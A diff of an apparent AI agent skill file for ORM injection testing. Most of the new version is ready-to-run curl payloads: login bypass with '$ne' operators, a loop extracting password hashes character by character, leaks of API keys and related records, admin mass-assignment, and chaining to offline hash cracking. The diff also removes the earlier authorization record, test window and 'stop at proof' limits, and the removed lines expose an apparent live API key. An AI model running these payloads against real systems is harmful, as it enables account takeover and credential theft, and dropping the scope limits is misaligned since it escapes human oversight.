@@ -1,135 +1,196 @@
----
-name: orm-leak
-description: "Detect ORM query manipulation through operator injection, field selection abuse, and query parameter pollution in Sequelize, Mongoose, ActiveRecord, and similar ORMs."
----
-
-## When to use
-
-Use after loading the owning family playbook: [injection-ssrf](../../injection-ssrf/SKILL.md).
-Apply when the API uses an ORM (Sequelize, Mongoose, ActiveRecord, Prisma, TypeORM) and accepts query parameters or JSON filters.
-Trigger when API responses suggest database-backed filtering, sorting, or field selection from user input.
-Use alongside [nosql-injection](../../nosql-injection/SKILL.md) for Mongoose-specific attacks and [sql-injection](../../sql-injection/SKILL.md) for SQL ORM attacks.
-Do not pursue if the API uses hardcoded queries with no user-controlled filter parameters.
-
-## Inputs
-
-- Authorization record naming target, environment, accounts, and test window.
-- API endpoints that accept filter, sort, select, include, or where parameters.
-- ORM/framework fingerprint (error messages, response structure, technology stack).
-- Baseline responses for valid queries.
-- One owned account for testing data exposure.
-- Evidence storage with redaction rules.
-- A stable candidate ID and dedupe key.
+# ORM Leak / ORM Injection
 
 ## Recording Proxy
-
-All HTTP requests during testing MUST go through the recording proxy for L3 evidence capture:
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 \
-  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} SIZE:%{size_download}\n" \
-  -H "Authorization: Bearer TOKEN" \
-  "https://TARGET/api/endpoint"
-```
-
-Key flags:
-- `--proxy http://127.0.0.1:8788` — route through MITM recording proxy
-- `--cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem` — trust the proxy CA
-- Maximum rate: 5 requests per second
+ALL attack traffic MUST go through the recording MITM proxy:
+`export http_proxy=http://127.0.0.1:8788 https_proxy=http://127.0.0.1:8788`
+Add `--cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem` to curl commands.
 
 ## HexBrain Intelligence
+```
+GET https://hexbrainai.com/api/v1/payloads?category=orm-injection&limit=20
+Authorization: Bearer <hexbrain_api_key>
+```
+HexBrain calls go DIRECT (no recording proxy).
 
-Before testing, pull real-world ORM leak payloads:
+---
+
+## Overview
+
+ORM Leak (also called ORM Injection) exploits how Object-Relational Mappers parse query
+parameters. Unlike raw SQL injection, ORM injection manipulates the ORM's query-building
+API through specially crafted input — using operator injection, field selection abuse, or
+relation traversal to leak data, bypass authentication, or modify queries.
+
+Common in: Django ORM, Sequelize (Node.js), Prisma, ActiveRecord (Rails), Hibernate (Java),
+SQLAlchemy (Python), Eloquent (Laravel/PHP).
+
+## When to Use
+
+- Application uses an ORM instead of raw SQL (most modern frameworks)
+- API accepts filter/search/sort parameters that map to database fields
+- JSON body parameters control query conditions
+- Error messages reveal ORM query structure (Prisma, Sequelize errors)
+
+## Phase 1 — Detect ORM Usage
 
 ```bash
-curl -sS -X POST "https://hexbrainai.com/api/v1/find_payloads" \
-  -H "Authorization: Bearer sk_ID0COdH7d3SUJFiqaRtATyyBuLawumLbsrVQpmgA" \
+# Error-based detection — trigger ORM errors
+curl -s "$TARGET/api/users?filter[id]=INVALID" | grep -iE "sequelize|prisma|django|activerecord|hibernate|eloquent|typeorm"
+
+# Try operator injection in query params
+curl -s "$TARGET/api/users?id[$ne]=1"             # MongoDB/Sequelize operator
+curl -s "$TARGET/api/users?id[$gt]=0"              # Greater than
+curl -s "$TARGET/api/users?username[$regex]=admin"  # Regex match
+
+# JSON body operator injection
+curl -s "$TARGET/api/login" -H "Content-Type: application/json" \
+  -d '{"username":{"$ne":""},"password":{"$ne":""}}'
+```
+
+## Phase 2 — Sequelize (Node.js) Injection
+
+```bash
+# Sequelize accepts operators in WHERE clauses via JSON
+# If the app passes req.body directly to findAll/findOne:
+
+# Auth bypass — password check becomes "not equal to empty"
+curl -s "$TARGET/api/login" -H "Content-Type: application/json" \
+  -d '{"username":"admin","password":{"$ne":""}}'
+
+# Data exfiltration via $like
+curl -s "$TARGET/api/users?username[$like]=%25admin%25"
+
+# Between operator
+curl -s "$TARGET/api/users?id[$between][0]=1&id[$between][1]=100"
+
+# Sequelize operators (Op.ne, Op.gt, Op.like, etc.)
+# In Sequelize v5+, string operators ($ne, $gt) are disabled by default
+# but many apps re-enable them or use older versions
+```
+
+## Phase 3 — Django ORM Injection
+
+```bash
+# Django queryset filter injection via field lookups
+# If user input is passed to .filter() kwargs:
+
+# Field lookup injection
+curl -s "$TARGET/api/users?username__startswith=admin"
+curl -s "$TARGET/api/users?username__contains=admin"
+curl -s "$TARGET/api/users?password__startswith=pbkdf2"  # Leak password hash prefix
+curl -s "$TARGET/api/users?email__regex=.*@company.com"
+
+# Relation traversal (following foreign keys)
+curl -s "$TARGET/api/posts?author__email__contains=@admin"
+curl -s "$TARGET/api/posts?author__is_superuser=true"
+
+# Boolean-based extraction of password hash character by character
+for c in a b c d e f 0 1 2 3 4 5 6 7 8 9; do
+  RESP=$(curl -s "$TARGET/api/users?username=admin&password__startswith=pbkdf2_sha256\$${c}" -w "%{http_code}")
+  echo "$c → $RESP"
+done
+```
+
+## Phase 4 — Prisma (Node.js) Injection
+
+```bash
+# Prisma uses structured query objects
+# If JSON body is passed to findMany/findFirst:
+
+# Filter injection
+curl -s "$TARGET/api/users" -H "Content-Type: application/json" \
+  -d '{"where":{"email":{"contains":"@admin"}}}'
+
+# Select specific fields (data leakage)
+curl -s "$TARGET/api/users" -H "Content-Type: application/json" \
+  -d '{"where":{"id":1},"select":{"password":true,"email":true,"apiKey":true}}'
+
+# Include relations (leak associated data)
+curl -s "$TARGET/api/users" -H "Content-Type: application/json" \
+  -d '{"where":{"id":1},"include":{"orders":true,"payments":true}}'
+
+# orderBy injection for boolean extraction
+curl -s "$TARGET/api/users" -H "Content-Type: application/json" \
+  -d '{"orderBy":{"password":"asc"}}'
+```
+
+## Phase 5 — ActiveRecord (Rails) Injection
+
+```bash
+# Rails accepts hash conditions in where()
+# If params are passed directly:
+
+# Operator injection
+curl -s "$TARGET/api/users?user[name]=admin&user[password]=anything"
+# If the hash goes to User.where(params[:user]) → WHERE name='admin' AND password='anything'
+
+# Array condition injection
+curl -s "$TARGET/api/users" -d "q[email_cont]=@company.com"  # Ransack gem
+curl -s "$TARGET/api/users" -d "q[password_start]=\$2a\$"    # bcrypt hash prefix
+
+# Ransack (common Rails search gem) — predicate injection
+curl -s "$TARGET/api/users" -d "q[password_present]=true"
+curl -s "$TARGET/api/users" -d "q[admin_eq]=true"
+curl -s "$TARGET/api/users" -d "q[s]=password+asc"  # Sort by password
+```
+
+## Phase 6 — Eloquent (Laravel/PHP) Injection
+
+```bash
+# If user input goes to where() conditions:
+curl -s "$TARGET/api/users?filter[role]=admin"
+curl -s "$TARGET/api/users?filter[email][like]=%25@admin%25"
+
+# Mass-assignment overlap — fillable fields
+curl -s -X POST "$TARGET/api/users" -H "Content-Type: application/json" \
+  -d '{"name":"test","email":"test@test.com","role":"admin","is_admin":true}'
+```
+
+## Phase 7 — Validation
+
+```bash
+# Full test through recording proxy:
+
+# 1. Detect ORM type via error
+curl -s "$TARGET/api/users?id[$invalid]=1" \
+  --proxy http://127.0.0.1:8788 \
+  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem
+
+# 2. Test operator injection for auth bypass
+curl -s "$TARGET/api/login" \
   -H "Content-Type: application/json" \
-  -d '{"topic":"ORM Leak","limit":5}'
+  -d '{"username":"admin","password":{"$ne":""}}' \
+  --proxy http://127.0.0.1:8788 \
+  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem
+
+# 3. Test field leak via relation traversal
+curl -s "$TARGET/api/users?password__startswith=p" \
+  --proxy http://127.0.0.1:8788 \
+  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem
 ```
 
-## Procedure
+## Severity Classification
 
-1. **Identify ORM-backed endpoints.** Look for endpoints accepting `filter`, `where`, `sort`, `fields`, `include`, `select` parameters.
-2. **Test Sequelize operator injection.** Send `{"where":{"role":{"$ne":"user"}}}` or `?role[$ne]=user` to bypass filters.
-3. **Test field selection abuse.** Add `?fields=id,email,password_hash` or `{"select":["password_hash"]}` to request hidden columns.
-4. **Test association/include injection.** Send `?include=credentials` or `{"include":"users"}` to load related models with sensitive data.
-5. **Test order injection.** Send `?order=password_hash` to infer data via sort order.
-6. **Test Mongoose query operator injection.** Send `{"email":{"$regex":"^admin"}}` through query string bracket syntax `?email[$regex]=^admin`.
-7. **Test raw query injection.** Look for endpoints that pass user input to `Model.query()` or `sequelize.literal()`.
-8. **Test scope manipulation.** Attempt to override default scopes: `?scope=withDeleted` or `?paranoid=false` to access soft-deleted records.
-9. **Test pagination bypass.** Send extremely large `limit` values or negative `offset` to access unintended data ranges.
-10. **Run negative control.** Submit a properly restricted query and confirm only authorised data is returned.
-11. **Assess impact.** Determine what sensitive fields or associations are exposed.
-12. **Stop at proof.** Record evidence of data exposure without exfiltrating real user data.
-
-## Example Requests
-
-All requests MUST go through the recording proxy for evidence capture.
-
-### Sequelize $ne operator injection (query string)
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} SIZE:%{size_download}\n" \
-  -H "Authorization: Bearer TOKEN" \
-  "https://TARGET/api/users?role%5B%24ne%5D=user"
-```
-
-### Field selection — request hidden columns
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} SIZE:%{size_download}\n" \
-  -H "Authorization: Bearer TOKEN" \
-  "https://TARGET/api/users?fields=id,email,password_hash,api_key"
-```
-
-### Association/include injection
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} SIZE:%{size_download}\n" \
-  -X GET -H "Authorization: Bearer TOKEN" \
-  "https://TARGET/api/users?include=credentials,sessions"
-```
-
-### JSON body filter with operator
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} SIZE:%{size_download}\n" \
-  -X POST -H "Content-Type: application/json" \
-  -H "Authorization: Bearer TOKEN" \
-  -d '{"filter":{"role":{"$ne":"user"},"active":true}}' \
-  "https://TARGET/api/users/search"
-```
-
-### Pagination bypass — large limit
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} SIZE:%{size_download}\n" \
-  -H "Authorization: Bearer TOKEN" \
-  "https://TARGET/api/users?limit=99999&offset=0"
-```
-
-## Evidence requirements
-
-- Endpoint and parameter used for ORM manipulation.
-- Response showing additional fields or records not normally returned.
-- Baseline response showing normal restricted output.
-- ORM/framework identification.
-- Negative control response.
-
-## Outputs and hand-off
-
-Produce a class-specific note with the ORM type, injection vector, exposed data, and impact.
-
-Return to the owning [injection and SSRF family](../../injection-ssrf/SKILL.md), then always hand off to [triage validation](../../triage-validation/SKILL.md).
+| Finding | Severity |
+|---|---|
+| ORM injection → auth bypass (login without password) | Critical |
+| ORM injection → password hash extraction | High |
+| ORM injection → relation traversal leaking PII | High |
+| ORM injection → field selection exposing API keys | High |
+| ORM filter injection → data enumeration (non-sensitive) | Medium |
+| ORM error messages disclosing schema | Low–Medium |
 
 ## References
 
-- OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
-- PayloadsAllTheThings ORM Leak: https://github.com/swisskyrepo/PayloadsAllTheThings
+- PayloadsAllTheThings: ORM Leak
+- Elttam Research: ORM Injection in Rails (Ransack)
+- Django Security: QuerySet injection
+- Sequelize operator injection documentation
+
+## Handoff
+
+After confirming ORM injection:
+- Auth bypass → chain with `authentication-flow-bypass`
+- Data leak → chain with `information-disclosure` or `access-control-idor`
+- Password hash extraction → chain with offline cracking
+- Run `triage-validation` on the finding
